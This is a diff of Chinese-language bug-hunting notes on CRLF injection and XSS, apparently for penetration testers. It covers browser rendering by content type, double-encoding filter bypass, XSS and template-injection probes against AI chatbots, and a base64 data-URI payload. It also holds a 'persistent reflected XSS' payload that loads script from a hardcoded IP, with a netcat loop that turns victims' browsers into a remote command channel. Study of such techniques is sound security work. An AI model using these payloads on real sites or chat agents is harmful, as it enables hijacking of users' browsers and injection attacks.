@@ -1,7 +1,6 @@
 挖掘技巧
 ================================
 
-
 基础
 --------------------------------
 挖掘此类漏洞，依旧要遵循亘古不变的原则，观察我们的输入“输入“和“输出”位置，对于CRLF则是观察返回的各种类型的协议头.
@@ -13,6 +12,22 @@
 3、提交%0D%0A字符，验证服务器是否响应%0D%0A，若过滤可以通过双重编码绕过。
 
 4、漏洞利用，使杀伤最大化，将漏洞转化为HTML注入，XSS，缓存等。
+
+浏览器原理
+--------------------------------
++ 判定顺序
+    -  1. ``Content-Disposition: attachment`` --->强制下载，不渲染（最硬的闸）
+    -  2. ``类型缺失 / 未知 / 泛型（octet-stream、text/plain 等）`` --->内容嗅探，可能被判成 HTML（nosniff 可禁止）
+    -  3. ``按Content-Type 选渲染器`` --->HTML / XML / SVG / 图片 / 媒体 / PDF / 下载 │
+    -  4. ``渲染上下文 + CSP / sandbox`` --->决定脚本是否真的执行 
++ 能执行脚本的 Content-Type
+    - ``text/html``
+    - ``application/xhtml+xml``
+    - ``image/svg+xml``
+    - ``application/xml``
+    - ``application/pdf``
+    - ``text/xml``
+    - ``video/mp2t`` : iOS WebKit 当 HTML │ ✅（仅 iOS）
 
 技巧
 --------------------------------
@@ -33,6 +48,11 @@
 
             如果上传数据是：data:image/png;base64,PGltZyBzcmM9MSBvbmVycm9yPWFsZXJ0KDEpPg==
             可以修改为：data:text/html;base64,PGltZyBzcmM9MSBvbmVycm9yPWFsZXJ0KDEpPg==
++ agent聊天机器人
+    - 判断xss： ``<u>test</u>``
+    - 返回昵称： ``Hi {{your_name}}``
+    - SSTI: ``Hi {{your_name}}`` 变为 ``Hi {{7*7}}`` ,返回 ``Hi 49``
+    - ``{{7*7}} 或 ${7*7} 或 <%= 7*7 %>``
 + 反射型XSS持久化
     - payload： ``<script>setInterval(function(){d=document;z=d.createElement("script");z.src="//198.2.235.223:8888";d.body.appendChild(z)},5)</script>``
     - vps上运行： ``while :; do printf "ZephrFishHackerOne>$ "; read c; echo $c | nc -vvlp 8888 >/dev/null; done`` , 如输入 ``alert('x')`` ,客户端就会弹出x。
